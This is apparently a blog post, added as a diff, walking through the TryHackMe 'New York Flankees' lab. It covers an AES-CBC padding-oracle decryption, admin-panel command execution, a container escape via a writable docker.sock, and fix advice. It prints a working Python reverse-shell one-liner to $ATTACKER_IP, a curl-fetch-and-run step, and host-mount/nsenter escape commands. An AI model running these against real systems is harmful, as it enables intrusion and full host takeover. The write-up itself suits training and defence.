@@ -1,0 +1,173 @@
+---
+title: 'New York Flankees'
+description: 'An AES-CBC padding oracle on a /api/debug endpoint decrypts admin credentials; the admin panel runs commands for a Python reverse shell into a Docker container, and a writable docker.sock mounts the host for root.'
+date: 2026-08-04
+platform: tryhackme
+room: 'New York Flankees'
+roomUrl: 'https://tryhackme.com/room/thenewyorkflankees'
+difficulty: medium
+tags:
+  - 'web'
+  - 'crypto'
+  - 'padding-oracle'
+  - 'rce'
+  - 'docker'
+  - 'container-escape'
+  - 'privesc'
+  - 'python'
+vulnClasses:
+  - 'padding oracle attack'
+  - 'exposed debug interface'
+  - 'authenticated remote code execution'
+  - 'privileged container escape'
+translation: done
+draft: false
+---
+
+## **TryHackMe: New York Flankees — A Padding Oracle, an Admin-Panel RCE, and a docker.sock Container Escape**
+
+_A walkthrough of the medium-difficulty "The New York Flankees" on TryHackMe. A debug page leaks a_ _`/api/debug/<HEX>`_ _endpoint whose comments shout AES, CBC and PKCS — and whose sponsor is "Oracle." It is a textbook_ **\*AES-CBC padding oracle\*\***: we decrypt the ciphertext from the page source to recover admin credentials, log in, abuse the admin panel's command execution for a Python reverse shell, and land as root inside a Docker container. A writable\* _`docker.sock`_ _lets us mount the host filesystem and_ _`nsenter`_ _into PID 1 for root on the box._
+
+> Flags, credentials, and encryption keys are redacted. The attacker IP is shown as `$ATTACKER_IP` and target log octets as `10.x.x.x`. The New York Flankees is authorized training on TryHackMe; everything here was performed against that sanctioned target.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Port 8080 serves an app with a **Stefan Test** debug page. Its source makes a `GET /api/debug/<HEX_DATA>` request, the comments name **AES / CBC / PKCS**, and the sponsor is literally **Oracle** — a **padding oracle**. The endpoint leaks padding validity (valid padding vs `Decryption error`), so **padre** (or padbuster) runs an **AES-CBC padding oracle attack** to decrypt the ciphertext → **`stefan1197:<redacted>`** admin credentials (the first flag). Logging in, the **admin panel executes commands** (OK-only responses). `nc` is blocked but **python3** runs, so we `curl` a Python reverse shell to `/tmp` and execute it → **root inside a Docker container**. `env` dumps the admin-panel and docker flags plus `CTF_ENCRYPTION_KEY`/`IV`. **deepce** confirms **`/run/docker.sock`** **is writable**; we `docker run` a present image with `-v /:/host` / `--privileged --pid=host` and **`nsenter --target 1`** into the host namespaces → root on the host → **flag.txt**.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+8080/tcp open  http    (padding-oracle-app) — "Hello world!"
+```
+
+The site has Blog, **Stefan Test**, and **Admin Login** links. Admin Login gives no feedback (no user enumeration, no spray). Stefan Test is a static debug page — and that is where the chain begins.
+
+### **Step 1 — Spot the padding oracle**
+
+The Stefan Test page source contains a JS snippet that calls a debug endpoint with a long hex blob, commented with AES/CBC/PKCS:
+
+```text
+// Submit the AES/CBC/PKCS payload to get an auth token
+xhr.open("GET", "http://localhost/api/debug/" +
+  "39353661...1F810EF4", true);   // <IV || ciphertext> as hex
+```
+
+Sending the original hex returns _"Custom authentication successful"_; flipping any byte returns a decryption/padding error. A sponsor named "Oracle" plus AES-CBC plus a padding-validity oracle is the whole hint.
+
+<Callout type="insight">
+
+AES-CBC with PKCS#7 leaks one bit per request — _is the padding valid?_ — and that is enough. A chosen-ciphertext attack recovers the intermediate state block by block and, XORed with the previous ciphertext block, the plaintext. No key is ever needed: the server's own error messages do the decryption for you.
+
+</Callout>
+
+### **Step 2 — Decrypt the ciphertext (padre / padbuster)**
+
+`padre` is fast and confirms the oracle, block size 16, and decrypts the blob to credentials:
+
+```text
+./padre-linux-amd64 -err "Decryption error" -e lhex \
+  -u 'http://$IP:8080/api/debug/$' \
+  '39353661...1F810EF4'
+# [+] padding oracle confirmed   detected block length: 16
+# [1/1] stefan1197:<redacted>
+```
+
+The same with the classic `padbuster` (block size 16, lower-hex encoding `-encoding 1`) decrypts block 1 to `stefan1197:<redacted>` — admin console credentials and the answer to the first question.
+
+### **Step 3 — Admin-panel command execution → Python reverse shell**
+
+Logging into the admin panel reveals the admin-panel flag and a command box that only returns _OK_ on success. `nc` and a plain ping fail — the environment is restricted (a container) — but **python3** is present. So we serve a Python reverse shell, pull it with `curl`, and run it:
+
+```text
+# revshell.py
+import os,pty,socket;s=socket.socket();s.connect(("$ATTACKER_IP",4444));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("bash")
+```
+
+```text
+# via the admin command box:
+curl http://$ATTACKER_IP/revshell.py -o /tmp/revshell.py
+chmod +x /tmp/revshell.py
+python3 /tmp/revshell.py
+```
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x
+root@02e849f307cc:/# id
+# uid=0(root) gid=0(root)
+```
+
+We are root — but inside a Docker container (`.dockerenv` present). `env` leaks everything, including the flags and the AES key/IV behind the whole room:
+
+```text
+root@02e849f307cc:/# env
+# CTF_ADMIN_PANEL_FLAG=THM{<redacted>}
+# CTF_DOCKER_FLAG=THM{<redacted>}
+# CTF_USERNAME=stefan1197
+# CTF_PASSWORD=<redacted>
+# CTF_ENCRYPTION_KEY=<redacted>   CTF_ENCRYPTION_IV=<redacted>
+```
+
+### **Step 4 — Escape via a writable docker.sock**
+
+**deepce** (and a manual check) shows the Docker socket is mounted into the container and writable:
+
+```text
+find / -type f -name docker.sock 2>/dev/null   # /run/docker.sock
+ls -al /run/docker.sock
+# srw-rw---- 1 root 119 0 ... /run/docker.sock   (writable -> we can talk to the daemon)
+```
+
+A writable socket means full control of the Docker daemon. We list the images already on the host and start one that mounts the host root, then enter the host's namespaces with `nsenter` on PID 1:
+
+```text
+docker images   # padding-oracle-app_web, gradle:7-jdk11 (d5954e1d9fa4), openjdk:11 ...
+
+docker run -it -v /:/host d5954e1d9fa4 chroot /host/ bash
+docker run -it --rm --pid=host --privileged d5954e1d9fa4 bash
+nsenter --target 1 --mount --uts --ipc --net --pid -- bash
+# root@ip-10-x-x-x:/#   (host namespace)
+cat /flag.txt
+# THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — unauthenticated to host root (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H`\*\***).** A debug endpoint turns AES-CBC into a decryption oracle, handing over admin credentials with no key and no brute force. The admin panel then provides authenticated command execution, which in a container with a **writable\*\* **`docker.sock`** is equivalent to root on the host: any user who can reach the daemon can mount `/` and enter PID 1's namespaces. The scope change (container → host) is total.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Remove the padding oracle.** Use authenticated encryption (AES-GCM) or encrypt-then-MAC, return a single generic error for any decryption failure, and never expose a decrypt-and-report debug endpoint in production.
+2. **Don't execute user input.** The admin panel should not run arbitrary commands; if it must, use a strict allow-list and no shell.
+3. **Never mount** **`docker.sock`** **into a container** — it is equivalent to host root. If the app genuinely needs the daemon, use a brokered, least-privilege API instead, and run the container unprivileged with a read-only root FS.
+4. **Rotate the leaked** **`CTF_ENCRYPTION_KEY`\*\***/IV and all credentials\*\*, and keep secrets out of process environment variables where any RCE can read them.
+
+</Callout>
+
+### **Takeaways**
+
+- **The hint is in the source — and the sponsor.** AES + CBC + PKCS + "Oracle" is a padding oracle; the leaking `/api/debug` endpoint is the oracle itself.
+- **Padding oracles need no key.** The server's valid/invalid-padding responses decrypt the ciphertext for you — here, straight to admin credentials.
+- **`whoami`** **root can still be a prisoner.** Root inside a container is only as powerful as its escape; always check for `.dockerenv` and a mounted socket.
+- **A writable** **`docker.sock`** **is game over.** Mount the host, `chroot`/`nsenter`, done — container-to-host root in three commands.
+
+Thanks for reading. The New York Flankees chains a clean crypto bug into a classic container escape — a reminder that a "debug" oracle and a convenience-mounted Docker socket are each enough to lose the whole host.
